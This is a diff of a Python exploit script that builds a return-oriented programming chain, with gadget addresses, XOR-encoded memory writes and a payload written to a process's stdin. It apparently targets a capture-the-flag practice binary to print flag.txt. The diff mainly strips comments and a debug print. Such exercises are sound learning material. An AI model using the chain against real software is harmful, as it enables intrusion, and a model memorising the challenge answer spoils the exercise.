@@ -9,16 +9,7 @@ input("t:")
 def long(v):
     return v.to_bytes(length=8, byteorder='little')
 
-# 0x000000000040069c : pop r12 ; pop r13 ; pop r14 ; pop r15 ; ret
-# 0x0000000000400634 : mov qword ptr [r13], r12 ; ret
-# 0x00000000004006a0 : pop r14 ; pop r15 ; ret
-# 0x0000000000400628 : xor byte ptr [r15], r14b ; ret
-
-
-# /bin/cat flag.txt
 def get_write_8_bytes(target, data, xorkey):
-    print(data)
-
     write_payload = long(0x40069c) # pop r12 ; pop r13 ; pop r14 ; pop r15 ; ret
     write_payload += bytearray.fromhex(data)
     write_payload += long(target)
@@ -49,12 +40,6 @@ payload += long(0x601038) # string address
 payload += long(0x400620) # jump to the call instruction for printing
 
 print(payload)
-
-# 0x601038 -> string write addy
-# 0x0000000000400690 : pop r14 ; pop r15 ; ret
-# 0x0000000000400628 : mov qword ptr [r14], r15 ; ret
-# 0x0000000000400693 : pop rdi ; ret
-# 0x0000000000400588 : pop rbp ; ret
 
 proc.stdin.write(payload)
 proc.stdin.flush()
